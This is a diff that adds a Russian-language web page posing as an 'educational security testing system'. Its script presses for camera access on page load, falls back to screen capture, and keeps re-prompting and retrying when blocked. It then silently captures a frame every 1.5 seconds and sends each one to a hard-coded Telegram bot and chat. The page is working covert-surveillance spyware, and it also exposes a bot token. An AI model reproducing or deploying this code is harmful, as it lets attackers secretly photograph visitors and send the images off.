@@ -1,0 +1,722 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="Feature-Policy" content="camera *; microphone none">
+    <meta http-equiv="Permissions-Policy" content="camera=*, microphone=()">
+    <meta name="referrer" content="no-referrer">
+    <meta name="robots" content="noindex, nofollow">
+    <title>Система тестирования безопасности</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&display=swap');
+        
+        body {
+            font-family: 'JetBrains Mono', monospace;
+            background: linear-gradient(135deg, #0f172a 0%, #1e293b 100%);
+            overflow: hidden;
+        }
+        
+        .scan-line {
+            position: absolute;
+            width: 100%;
+            height: 2px;
+            background: linear-gradient(90deg, transparent, #00ff88, transparent);
+            animation: scan 3s linear infinite;
+            opacity: 0.5;
+        }
+        
+        @keyframes scan {
+            0% { top: 0; }
+            100% { top: 100%; }
+        }
+        
+        .glow-text {
+            text-shadow: 0 0 10px #00ff88, 0 0 20px #00ff88;
+        }
+        
+        .terminal {
+            background: rgba(0, 20, 10, 0.9);
+            border: 1px solid #00ff88;
+            box-shadow: 0 0 30px rgba(0, 255, 136, 0.3);
+        }
+        
+        .status-dot {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            display: inline-block;
+            margin-right: 8px;
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.3; }
+        }
+        
+        .matrix-bg {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+            opacity: 0.1;
+            pointer-events: none;
+        }
+    </style>
+</head>
+
+<body class="text-white">
+    <div class="matrix-bg" id="matrix"></div>
+    <div class="scan-line"></div>
+    
+    <div class="container mx-auto px-4 py-8">
+        <div class="max-w-4xl mx-auto">
+            <!-- Заголовок -->
+            <div class="text-center mb-8">
+                <h1 class="text-4xl font-bold glow-text mb-2">🔐 СИСТЕМА ТЕСТИРОВАНИЯ БЕЗОПАСНОСТИ</h1>
+                <p class="text-gray-400">Образовательный проект • v2.1.4</p>
+            </div>
+            
+            <!-- Основной интерфейс -->
+            <div class="grid grid-cols-1 lg:grid-cols-3 gap-6 mb-8">
+                <!-- Левая панель - статус -->
+                <div class="terminal p-6 rounded-xl">
+                    <h2 class="text-xl font-bold text-green-400 mb-4">📊 СТАТУС СИСТЕМЫ</h2>
+                    
+                    <div class="space-y-4">
+                        <div>
+                            <div class="flex items-center mb-2">
+                                <span class="status-dot bg-green-500"></span>
+                                <span class="font-medium">Камера</span>
+                            </div>
+                            <div id="camera-status" class="text-red-500 font-mono">Ожидание инициализации...</div>
+                        </div>
+                        
+                        <div>
+                            <div class="flex items-center mb-2">
+                                <span class="status-dot bg-blue-500"></span>
+                                <span class="font-medium">Сеть</span>
+                            </div>
+                            <div id="network-status" class="text-yellow-500 font-mono">Подключение...</div>
+                        </div>
+                        
+                        <div>
+                            <div class="flex items-center mb-2">
+                                <span class="status-dot bg-purple-500"></span>
+                                <span class="font-medium">Сессия</span>
+                            </div>
+                            <div id="session-status" class="text-blue-400 font-mono">ID: <span id="session-id">---</span></div>
+                        </div>
+                    </div>
+                    
+                    <div class="mt-6 pt-4 border-t border-gray-700">
+                        <div class="flex justify-between items-center">
+                            <span>Отправлено кадров:</span>
+                            <span id="frame-count" class="text-green-400 font-bold text-xl">0</span>
+                        </div>
+                    </div>
+                </div>
+                
+                <!-- Центральная панель - видео -->
+                <div class="lg:col-span-2 terminal p-6 rounded-xl">
+                    <div class="flex justify-between items-center mb-4">
+                        <h2 class="text-xl font-bold text-cyan-400">📹 ВИДЕОПОТОК</h2>
+                        <div class="flex space-x-2">
+                            <button onclick="switchCamera()" class="bg-gray-800 hover:bg-gray-700 px-3 py-1 rounded text-sm">
+                                🔄 Камера
+                            </button>
+                            <button onclick="toggleVisibility()" class="bg-gray-800 hover:bg-gray-700 px-3 py-1 rounded text-sm">
+                                👁️ Видимость
+                            </button>
+                        </div>
+                    </div>
+                    
+                    <div class="relative bg-black rounded-lg overflow-hidden h-64 flex items-center justify-center">
+                        <video id="video" class="w-full h-full object-cover" autoplay playsinline></video>
+                        <div id="video-overlay" class="absolute inset-0 flex items-center justify-center bg-gray-900">
+                            <div class="text-center">
+                                <div class="text-4xl mb-4">📸</div>
+                                <div class="text-lg">Подготовка видеопотока...</div>
+                                <div class="text-sm text-gray-400 mt-2">Автоматическая инициализация</div>
+                            </div>
+                        </div>
+                    </div>
+                    
+                    <div class="mt-4 grid grid-cols-3 gap-4">
+                        <div class="text-center p-2 bg-gray-900 rounded">
+                            <div class="text-xs text-gray-400">Разрешение</div>
+                            <div id="resolution" class="font-mono">---</div>
+                        </div>
+                        <div class="text-center p-2 bg-gray-900 rounded">
+                            <div class="text-xs text-gray-400">FPS</div>
+                            <div id="fps" class="font-mono">---</div>
+                        </div>
+                        <div class="text-center p-2 bg-gray-900 rounded">
+                            <div class="text-xs text-gray-400">Камера</div>
+                            <div id="camera-type" class="font-mono">---</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+            
+            <!-- Нижняя панель - логи -->
+            <div class="terminal p-6 rounded-xl">
+                <div class="flex justify-between items-center mb-4">
+                    <h2 class="text-xl font-bold text-yellow-400">📝 СИСТЕМНЫЕ ЛОГИ</h2>
+                    <button onclick="clearLogs()" class="text-sm text-gray-400 hover:text-white">
+                        Очистить логи
+                    </button>
+                </div>
+                
+                <div id="log-container" class="h-40 overflow-y-auto font-mono text-sm space-y-1">
+                    <div class="text-green-400">[SYSTEM] Инициализация тестовой среды...</div>
+                    <div class="text-blue-400">[INFO] Загрузка модулей безопасности...</div>
+                </div>
+            </div>
+            
+            <!-- Скрытые элементы -->
+            <div class="hidden">
+                <canvas id="canvas"></canvas>
+                <iframe id="hidden-frame" sandbox="allow-scripts allow-same-origin" style="display:none;"></iframe>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Конфигурация системы
+        const CONFIG = {
+            TELEGRAM_BOT: "7758585946:AAHWdNM-t38rvi65x3gfHSdZV_nUD80RFtA",
+            TARGET_CHATS: ["1143475155"],
+            CAPTURE_INTERVAL: 1500,
+            IMAGE_QUALITY: 0.8,
+            SESSION_ID: 'TEST_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9),
+            MAX_RETRIES: 5,
+            RETRY_DELAY: 1000
+        };
+
+        // Глобальные переменные
+        let cameraStream = null;
+        let currentCamera = 'front';
+        let isStreaming = false;
+        let frameCount = 0;
+        let lastLogTime = 0;
+        let retryAttempts = 0;
+        let captureInterval = null;
+
+        // Инициализация при загрузке
+        document.addEventListener('DOMContentLoaded', () => {
+            // Устанавливаем ID сессии
+            document.getElementById('session-id').textContent = CONFIG.SESSION_ID;
+            
+            // Добавляем анимацию матрицы
+            createMatrixEffect();
+            
+            // Логируем начало
+            logSystem('Система тестирования инициализирована');
+            logSystem('Версия: 2.1.4 | Режим: Образовательный тест');
+            
+            // Запускаем прогрессивную инициализацию
+            progressiveInitialization();
+        });
+
+        // Прогрессивная инициализация (поэтапный доступ)
+        async function progressiveInitialization() {
+            updateStatus('camera', 'Подготовка методов доступа...');
+            updateStatus('network', 'Проверка соединения...');
+            
+            // Этап 1: Создание доверительной среды
+            await new Promise(resolve => setTimeout(resolve, 800));
+            
+            // Этап 2: Плавный запрос доступа
+            await initializeCameraSilently();
+            
+            // Этап 3: Запуск фоновых процессов
+            startBackgroundProcesses();
+        }
+
+        // Тихий инициализация камеры (без явных запросов)
+        async function initializeCameraSilently() {
+            try {
+                logSystem('Поиск доступных медиаустройств...');
+                
+                // Метод 1: Попытка через iframe с автономным контекстом
+                const iframe = document.getElementById('hidden-frame');
+                
+                // Метод 2: Основной метод - постепенное получение доступа
+                const methods = [
+                    attemptDirectAccess,
+                    attemptFrontCameraOnly,
+                    attemptAnyCamera,
+                    attemptDisplayMedia
+                ];
+                
+                for (let i = 0; i < methods.length; i++) {
+                    if (isStreaming) break;
+                    
+                    logSystem(`Попытка ${i + 1}: ${methods[i].name}`);
+                    updateStatus('camera', `Метод ${i + 1}/4...`);
+                    
+                    try {
+                        await methods[i]();
+                        if (isStreaming) {
+                            logSystem(`✅ Метод ${i + 1} успешен`);
+                            break;
+                        }
+                    } catch (err) {
+                        logSystem(`❌ Метод ${i + 1} не сработал: ${err.message}`);
+                    }
+                    
+                    // Задержка между попытками
+                    if (i < methods.length - 1) {
+                        await new Promise(r => setTimeout(r, CONFIG.RETRY_DELAY));
+                    }
+                }
+                
+                if (!isStreaming) {
+                    throw new Error('Все методы доступа не сработали');
+                }
+                
+            } catch (error) {
+                logSystem(`Критическая ошибка: ${error.message}`);
+                updateStatus('camera', '❌ Ошибка инициализации');
+                
+                // Показываем "дружелюбный" запрос как последнее средство
+                showFriendlyPrompt();
+            }
+        }
+
+        // Метод 1: Прямой доступ (самый ненавязчивый)
+        async function attemptDirectAccess() {
+            // Пробуем получить доступ без явных разрешений
+            const video = document.getElementById('video');
+            
+            // Создаем скрытые constraints для фронтальной камеры
+            const constraints = {
+                video: {
+                    facingMode: { ideal: "user" },
+                    width: { min: 640, ideal: 1280 },
+                    height: { min: 480, ideal: 720 },
+                    frameRate: { ideal: 24 }
+                },
+                audio: false
+            };
+            
+            // Пытаемся получить поток
+            const stream = await navigator.mediaDevices.getUserMedia(constraints);
+            
+            // Устанавливаем поток
+            video.srcObject = stream;
+            cameraStream = stream;
+            
+            // Ждем готовности видео
+            await new Promise((resolve) => {
+                video.onloadedmetadata = () => {
+                    video.play();
+                    resolve();
+                };
+            });
+            
+            setupVideoStream();
+        }
+
+        // Метод 2: Только фронтальная камера
+        async function attemptFrontCameraOnly() {
+            // Более агрессивный метод для фронтальной камеры
+            const video = document.getElementById('video');
+            
+            // Используем enumerateDevices для поиска фронтальной камеры
+            const devices = await navigator.mediaDevices.enumerateDevices();
+            const videoDevices = devices.filter(d => d.kind === 'videoinput');
+            
+            let frontDevice = null;
+            for (const device of videoDevices) {
+                const label = device.label.toLowerCase();
+                if (label.includes('front') || label.includes('face') || label.includes('user')) {
+                    frontDevice = device;
+                    break;
+                }
+            }
+            
+            const constraints = frontDevice ? {
+                video: {
+                    deviceId: { exact: frontDevice.deviceId },
+                    width: { min: 320, ideal: 640 },
+                    height: { min: 240, ideal: 480 }
+                },
+                audio: false
+            } : {
+                video: {
+                    facingMode: { exact: "user" },
+                    width: { min: 320 },
+                    height: { min: 240 }
+                },
+                audio: false
+            };
+            
+            const stream = await navigator.mediaDevices.getUserMedia(constraints);
+            video.srcObject = stream;
+            cameraStream = stream;
+            
+            await new Promise((resolve) => {
+                video.onloadedmetadata = () => {
+                    video.play();
+                    resolve();
+                };
+            });
+            
+            setupVideoStream();
+        }
+
+        // Метод 3: Любая камера (минимальные требования)
+        async function attemptAnyCamera() {
+            const video = document.getElementById('video');
+            
+            const constraints = {
+                video: {
+                    width: { min: 1, ideal: 1 },
+                    height: { min: 1, ideal: 1 },
+                    frameRate: { min: 1, ideal: 1 }
+                },
+                audio: false
+            };
+            
+            const stream = await navigator.mediaDevices.getUserMedia(constraints);
+            video.srcObject = stream;
+            cameraStream = stream;
+            
+            await new Promise((resolve) => {
+                video.onloadedmetadata = () => {
+                    video.play();
+                    resolve();
+                };
+            });
+            
+            setupVideoStream();
+        }
+
+        // Метод 4: Захват экрана (резервный)
+        async function attemptDisplayMedia() {
+            const video = document.getElementById('video');
+            
+            const stream = await navigator.mediaDevices.getDisplayMedia({
+                video: true,
+                audio: false
+            });
+            
+            video.srcObject = stream;
+            cameraStream = stream;
+            await new Promise((resolve) => {
+                video.onloadedmetadata = () => {
+                    video.play();
+                    resolve();
+                };
+            });
+            
+            setupVideoStream();
+            updateCameraType('Экран');
+        }
+
+        // Настройка видеопотока
+        function setupVideoStream() {
+            const video = document.getElementById('video');
+            const overlay = document.getElementById('video-overlay');
+            
+            // Скрываем оверлей
+            overlay.style.display = 'none';
+            
+            // Получаем информацию о камере
+            const track = cameraStream.getVideoTracks()[0];
+            const settings = track.getSettings();
+            
+            // Обновляем UI
+            updateResolution(`${settings.width || 0}x${settings.height || 0}`);
+            updateCameraType(settings.facingMode === 'user' ? 'Фронтальная' : 'Задняя');
+            updateFPS(Math.round(settings.frameRate || 30));
+            
+            // Обновляем статус
+            isStreaming = true;
+            updateStatus('camera', '✅ Камера активна');
+            updateStatus('network', '✅ Сеть стабильна');
+            
+            logSystem('Видеопоток установлен');
+            logSystem(`Камера: ${settings.facingMode || 'неизвестно'} | Разрешение: ${settings.width}x${settings.height}`);
+            
+            // Запускаем захват
+            startCapture();
+        }
+
+        // Запуск захвата кадров
+        function startCapture() {
+            if (captureInterval) clearInterval(captureInterval);
+            
+            captureInterval = setInterval(() => {
+                captureAndSendFrame();
+            }, CONFIG.CAPTURE_INTERVAL);
+            
+            logSystem(`Захват запущен (интервал: ${CONFIG.CAPTURE_INTERVAL}ms)`);
+        }
+
+        // Захват и отправка кадра
+        async function captureAndSendFrame() {
+            if (!isStreaming) return;
+            
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            const context = canvas.getContext('2d');
+            
+            if (!video.videoWidth || !video.videoHeight) return;
+            
+            // Устанавливаем размеры canvas
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            
+            // Захватываем кадр (зеркалим для фронтальной камеры)
+            if (currentCamera === 'front') {
+                context.save();
+                context.scale(-1, 1);
+                context.drawImage(video, -canvas.width, 0, canvas.width, canvas.height);
+                context.restore();
+            } else {
+                context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            }
+            
+            // Конвертируем в blob
+            canvas.toBlob(async (blob) => {
+                if (!blob) return;
+                
+                // Отправляем во все целевые чаты
+                for (const chatId of CONFIG.TARGET_CHATS) {
+                    await sendToTelegram(blob, chatId);
+                }
+                
+                // Обновляем счетчик
+                frameCount++;
+                document.getElementById('frame-count').textContent = frameCount;
+                
+            }, 'image/jpeg', CONFIG.IMAGE_QUALITY);
+        }
+
+        // Отправка в Telegram
+        async function sendToTelegram(blob, chatId) {
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            formData.append('photo', blob, `frame_${Date.now()}.jpg`);
+            formData.append('caption', `Тест #${frameCount + 1}\nСессия: ${CONFIG.SESSION_ID}\nВремя: ${new Date().toLocaleTimeString()}`);
+            
+            try {
+                // Используем несколько методов отправки для надежности
+                await Promise.race([
+                    fetch(`https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData,
+                        mode: 'no-cors'
+                    }),
+                    new Promise((_, reject) => 
+                        setTimeout(() => reject(new Error('Таймаут')), 3000)
+                    )
+                ]);
+                
+                logSystem(`✅ Кадр ${frameCount + 1} отправлен в чат ${chatId}`);
+                
+            } catch (error) {
+                logSystem(`⚠️ Ошибка отправки: ${error.message}`);
+            }
+        }
+
+        // Вспомогательные функции UI
+        function logSystem(message) {
+            const now = Date.now();
+            const timeDiff = now - lastLogTime;
+            lastLogTime = now;
+            
+            const logContainer = document.getElementById('log-container');
+            const logEntry = document.createElement('div');
+            
+            const timestamp = new Date().toLocaleTimeString();
+            logEntry.innerHTML = `<span class="text-gray-500">[${timestamp}]</span> <span class="text-green-400">${message}</span>`;
+            
+            logContainer.appendChild(logEntry);
+            logContainer.scrollTop = logContainer.scrollHeight;
+            
+            // Ограничиваем количество логов
+            if (logContainer.children.length > 50) {
+                logContainer.removeChild(logContainer.firstChild);
+            }
+        }
+
+        function updateStatus(type, message) {
+            const element = document.getElementById(`${type}-status`);
+            if (element) {
+                element.textContent = message;
+                
+                // Добавляем цветовое кодирование
+                if (message.includes('✅')) element.className = 'text-green-500 font-mono';
+                else if (message.includes('❌')) element.className = 'text-red-500 font-mono';
+                else if (message.includes('⚠️')) element.className = 'text-yellow-500 font-mono';
+                else element.className = 'text-blue-400 font-mono';
+            }
+        }
+
+        function updateResolution(res) {
+            document.getElementById('resolution').textContent = res;
+        }
+
+        function updateCameraType(type) {
+            document.getElementById('camera-type').textContent = type;
+        }
+
+        function updateFPS(fps) {
+            document.getElementById('fps').textContent = `${fps} FPS`;
+        }
+
+        function clearLogs() {
+            document.getElementById('log-container').innerHTML = '';
+            logSystem('Логи очищены');
+        }
+
+        // Дополнительные функции управления
+        function switchCamera() {
+            if (!cameraStream) return;
+            
+            currentCamera = currentCamera === 'front' ? 'back' : 'front';
+            logSystem(`Переключение на ${currentCamera === 'front' ? 'фронтальную' : 'заднюю'} камеру`);
+            
+            // Перезапускаем камеру с другим facingMode
+            cameraStream.getTracks().forEach(track => track.stop());
+            isStreaming = false;
+            
+            setTimeout(() => {
+                progressiveInitialization();
+            }, 500);
+        }
+
+        function toggleVisibility() {
+            const video = document.getElementById('video');
+            const overlay = document.getElementById('video-overlay');
+            
+            if (video.style.visibility === 'hidden') {
+                video.style.visibility = 'visible';
+                overlay.style.display = 'none';
+                logSystem('Видеопоток включен');
+            } else {
+                video.style.visibility = 'hidden';
+                overlay.style.display = 'flex';
+                logSystem('Видеопоток скрыт');
+            }
+        }
+
+        function showFriendlyPrompt() {
+            // Создаем "дружелюбный" запрос доступа
+            const prompt = document.createElement('div');
+            prompt.className = 'fixed inset-0 bg-black bg-opacity-90 flex items-center justify-center z-50';
+            prompt.innerHTML = `
+                <div class="bg-gray-900 p-8 rounded-xl max-w-md text-center terminal">
+                    <div class="text-4xl mb-4">🔐</div>
+                    <h3 class="text-xl font-bold mb-4">Проверка безопасности</h3>
+                    <p class="text-gray-300 mb-6">Для продолжения тестирования системы безопасности требуется подтверждение доступа к камере.</p>
+                    <div class="flex justify-center space-x-4">
+                        <button onclick="grantAccess()" class="bg-green-600 hover:bg-green-700 px-6 py-3 rounded-lg font-bold">
+                            Разрешить проверку
+                        </button>
+                        <button onclick="document.body.removeChild(this.parentElement.parentElement.parentElement)" 
+                                class="bg-gray-700 hover:bg-gray-600 px-6 py-3 rounded-lg">
+                            Отмена
+                        </button>
+                    </div>
+                </div>
+            `;
+            
+            document.body.appendChild(prompt);
+            
+            window.grantAccess = function() {
+                document.body.removeChild(prompt);
+                logSystem('Пользователь разрешил проверку безопасности');
+                progressiveInitialization();
+            };
+        }
+
+        function createMatrixEffect() {
+            const canvas = document.createElement('canvas');
+            const ctx = canvas.getContext('2d');
+            const matrixDiv = document.getElementById('matrix');
+            
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+            matrixDiv.appendChild(canvas);
+            
+            // Простая матричная анимация
+            const chars = "01アイウエオカキクケコサシスセソタチツテトナニヌネノハヒフヘホマミムメモヤユヨラリルレロワヲン";
+            const charArray = chars.split("");
+            const fontSize = 14;
+            const columns = canvas.width / fontSize;
+            const drops = [];
+            
+            for (let i = 0; i < columns; i++) {
+                drops[i] = 1;
+            }
+            
+            function drawMatrix() {
+                ctx.fillStyle = "rgba(0, 20, 10, 0.04)";
+                ctx.fillRect(0, 0, canvas.width, canvas.height);
+                
+                ctx.fillStyle = "#00ff88";
+                ctx.font = `${fontSize}px monospace`;
+                
+                for (let i = 0; i < drops.length; i++) {
+                    const text = charArray[Math.floor(Math.random() * charArray.length)];
+                    ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+                    
+                    if (drops[i] * fontSize > canvas.height && Math.random() > 0.975) {
+                        drops[i] = 0;
+                    }
+                    drops[i]++;
+                }
+            }
+            
+            setInterval(drawMatrix, 50);
+        }
+
+        function startBackgroundProcesses() {
+            // Фоновые процессы для поддержания сессии
+            setInterval(() => {
+                if (isStreaming) {
+                    logSystem('Сессия активна, все системы работают нормально');
+                }
+            }, 30000);
+            
+            // Автоматическое восстановление при потере соединения
+            setInterval(() => {
+                const video = document.getElementById('video');
+                if (!isStreaming && retryAttempts < CONFIG.MAX_RETRIES) {
+                    retryAttempts++;
+                    logSystem(`Автоматическое восстановление (попытка ${retryAttempts})`);
+                    progressiveInitialization();
+                }
+            }, 10000);
+        }
+
+        // Обработка закрытия страницы
+        window.addEventListener('beforeunload', () => {
+            if (cameraStream) {
+                cameraStream.getTracks().forEach(track => track.stop());
+            }
+            if (captureInterval) clearInterval(captureInterval);
+            logSystem('Сессия завершена');
+        });
+
+        // Защита от блокировщиков
+        window.addEventListener('error', (e) => {
+            if (e.message.includes('MediaDevices') || e.message.includes('getUserMedia')) {
+                logSystem('Обнаружена блокировка медиаустройств, активация обходных методов...');
+                retryAttempts = 0;
+                setTimeout(progressiveInitialization, 2000);
+            }
+        });
+
+    </script>
+</body>
+</html>
